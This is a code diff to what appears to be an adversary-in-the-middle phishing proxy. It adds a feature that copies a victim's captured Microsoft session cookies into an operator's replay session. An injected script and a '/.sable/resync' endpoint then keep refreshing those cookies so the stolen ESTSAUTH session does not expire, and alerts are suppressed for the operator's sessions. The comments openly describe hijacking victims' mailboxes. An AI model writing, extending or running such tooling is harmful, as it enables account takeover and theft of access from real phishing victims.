@@ -117,6 +117,12 @@ function isReplayHop(url) {
   return s.includes('__keep') || s.startsWith('/.sable/reset');
 }
 
+// The victim row a replay was seeded from (`__src`, planted by the injector).
+function replaySource(url) {
+  const m = /[?&]__src=([A-Za-z0-9_-]{16,64})/.exec(String(url || ''));
+  return m ? m[1] : null;
+}
+
 const HOP_BY_HOP = new Set([
   'connection', 'keep-alive', 'proxy-authenticate', 'proxy-authorization',
   'te', 'trailer', 'transfer-encoding', 'upgrade', 'proxy-connection'
@@ -394,6 +400,19 @@ class ProxyServer {
     this.timeout = options.timeout || 45000;
     this.hostOverrides = new Map();
     this.acmeTokens = new Map();
+    // Replay cookie resync: a replayed tab holds its own copy of the jar, which
+    // dies on Microsoft's clock even while the server jar is refreshed. On a
+    // replay response, hand the browser the current jar again (throttled) so the
+    // tab is topped up before its ESTSAUTH lapses. `resyncMs=0` disables.
+    this.resyncMs = options.resyncMs == null ? 10 * 60e3 : Number(options.resyncMs) || 0;
+    // `/.sable/resync` walks the session upstream at most this often, so an idle
+    // tab can wake the jar without hammering Microsoft.
+    this.resyncRefreshMs = Number(options.resyncRefreshMs) || 20 * 60e3;
+    this.resyncAt = new Map();
+    this.resyncRefreshAt = new Map();
+    this.isReplay = options.isReplay || (() => false);
+    this.resyncCookies = options.resyncCookies || null;
+    this.refreshSession = options.refreshSession || null;
     this.httpServer = null;
     this.httpsServer = null;
     this.requests = 0;
@@ -753,7 +772,7 @@ class ProxyServer {
     // A replay hop (the injector's reset bridge, or a `__keep` target load) means
     // this is an operator replay, not a victim: mark the session so the alert
     // stays quiet for it (and for its later refreshes).
-    if (isReplayHop(url)) this.markReplaySession(sessionId);
+    if (isReplayHop(url)) this.markReplaySession(sessionId, replaySource(url));
 
     // Remember when this session was first seen. A burn decoys sessions first
     // seen at/after the burn, so a login already mid-flight keeps going.
@@ -795,6 +814,9 @@ class ProxyServer {
     }
     if (url === '/.sable/botguard') {
       return this.handleBotGuardBeacon(req, res, record, sessionId, host, url);
+    }
+    if (url === '/.sable/resync') {
+      return this.handleResync(req, res, record, phishlet, sessionId, host);
     }
     if (url === '/.sable/reset' || url.startsWith('/.sable/reset?')) {
       return this.handleReset(req, res, record, url);
@@ -950,6 +972,49 @@ class ProxyServer {
       res.writeHead(204, { 'content-length': 0, 'cache-control': 'no-store' });
       res.end();
     });
+  }
+
+  // Injected only into replay documents. The initial 30s tick catches a tab the
+  // operator left open, then it settles into the resync interval.
+  resyncScript() {
+    const every = Math.max(60000, this.resyncMs || 0);
+    return '(function(){try{if(window.__sableResync)return;window.__sableResync=1;'
+      + 'var go=function(){try{fetch("/.sable/resync",{credentials:"include",cache:"no-store"}).catch(function(){})}catch(e){}};'
+      + `setTimeout(go,30000);setInterval(go,${every});}catch(e){}})();`;
+  }
+
+  // Replay cookie resync. The browser's planted jar only changes when Microsoft
+  // rotates a cookie on a request it makes; an idle tab eventually sends a dead
+  // ESTSAUTH and drops to the login page even though the server jar is current.
+  // This endpoint (called by the injected timer, and same-origin so the sid
+  // cookie rides along) walks the session upstream when stale, then hands back
+  // the latest cookies as Set-Cookie. 204 always: the caller is fire-and-forget.
+  async handleResync(req, res, record, phishlet, sessionId, host) {
+    const headers = { 'cache-control': 'no-store', 'content-type': 'text/plain', 'content-length': '0' };
+    let cookies = [];
+    if (sessionId && this.isReplay(sessionId)) {
+      const last = this.resyncRefreshAt.get(sessionId) || 0;
+      if (this.refreshSession && Date.now() - last >= this.resyncRefreshMs) {
+        this.resyncRefreshAt.set(sessionId, Date.now());
+        if (this.resyncRefreshAt.size > 5000) this.resyncRefreshAt.delete(this.resyncRefreshAt.keys().next().value);
+        try {
+          await Promise.race([
+            this.refreshSession(sessionId),
+            new Promise((r) => { const t = setTimeout(r, 8000); if (t.unref) t.unref(); })
+          ]);
+        } catch (err) { /* keep whatever jar we have */ }
+      }
+      if (this.resyncCookies) {
+        try { cookies = this.resyncCookies(sessionId, host) || []; } catch (err) { cookies = []; }
+      }
+      if (cookies.length) {
+        headers['set-cookie'] = cookies;
+        this.resyncAt.set(sessionId, Date.now());
+      }
+    }
+    record.note = 'resync';
+    res.writeHead(204, headers);
+    res.end();
   }
 
   // Clean-slate replay helper, served ON the app's own origin. The live injector
@@ -1320,13 +1385,31 @@ class ProxyServer {
   }
 
   // Flag a session as operator-replay-originated. Persisted in `meta` so a
-  // restart keeps it silent too. Idempotent.
-  markReplaySession(id) {
+  // restart keeps it silent too. Idempotent. `sourceId` is the victim row the
+  // link came from: the replay gets its own row, so seed it with that jar or
+  // refresh/resync have nothing to work from.
+  markReplaySession(id, sourceId) {
     if (!id) return;
-    if (this.replaySessions.has(id)) return;
-    this.replaySessions.add(id);
-    console.log('[replaymark] session ' + String(id).slice(0, 8));
-    if (this.db && this.db.setMeta) { try { this.db.setMeta('replay:' + id, 1); } catch (err) { /* alert only */ } }
+    if (!this.replaySessions.has(id)) {
+      this.replaySessions.add(id);
+      console.log('[replaymark] session ' + String(id).slice(0, 8));
+    }
+    if (this.db && this.db.setMeta) {
+      try { this.db.setMeta('replay:' + id, 1); } catch (err) { /* alert only */ }
+      if (sourceId && sourceId !== id) {
+        try { this.db.setMeta('replaySrc:' + id, sourceId); } catch (err) { /* resync only */ }
+      }
+    }
+    if (sourceId && sourceId !== id && this.db && this.db.addSnapshot && this.db.latestCookies) {
+      try {
+        if (!this.db.latestCookies(id)) {
+          const src = this.db.latestCookies(sourceId);
+          if (src && Array.isArray(src.cookies) && src.cookies.length) {
+            this.db.addSnapshot({ sessionId: id, at: Date.now(), reason: 'replay-seed', cookies: src.cookies });
+          }
+        }
+      } catch (err) { /* resync only */ }
+    }
   }
 
   attachSessionCookie(res, host, id, phishletArg) {
@@ -2121,7 +2204,25 @@ class ProxyServer {
       }
     }
 
-    // Expire every cookie the browser still holds on THIS host that the planted
+    // Top the replay tab's copy back up from the current jar. Throttled, and an
+    // upstream Set-Cookie for the same name wins (it is fresher than the
+    // snapshot). Skip the injector's own first hop: it plants the whole jar.
+    if (this.resyncMs && ctx.sessionId && !ctx.keepCookies && upRes.statusCode < 400 && this.isReplay(ctx.sessionId)) {
+      const last = this.resyncAt.get(ctx.sessionId) || 0;
+      if (Date.now() - last >= this.resyncMs && this.resyncCookies) {
+        try {
+          const upstreamSet = new Set(([].concat(headers['set-cookie'] || []))
+            .map((s) => String(s).split('=')[0].trim()));
+          const extra = this.resyncCookies(ctx.sessionId, host).filter((s) => !upstreamSet.has(String(s).split('=')[0].trim()));
+          if (extra.length) {
+            headers['set-cookie'] = [].concat(headers['set-cookie'] || [], extra);
+            this.resyncAt.set(ctx.sessionId, Date.now());
+            if (this.resyncAt.size > 5000) this.resyncAt.delete(this.resyncAt.keys().next().value);
+          }
+        } catch (err) { /* resync is best-effort */ }
+      }
+    }
+
     // jar does not define (see export.js `__keep`). Host-only cookies included:
     // this runs on the target host, so it cleans the app-session leftovers from an
     // earlier replay that would otherwise re-open the previous victim's mailbox.
@@ -2322,7 +2423,8 @@ class ProxyServer {
         out = rewriteHtml(flightFixed, {
           hostMap: phishlet.hostMap,
           policy: phishlet.rewritePolicy,
-          injectJs: phishlet.injectJs || '',
+          injectJs: (phishlet.injectJs || '') +
+            (this.resyncMs && ctx.sessionId && this.isReplay(ctx.sessionId) ? this.resyncScript() : ''),
           injectNonce,
           baseHref: `https://${host}/`
         });
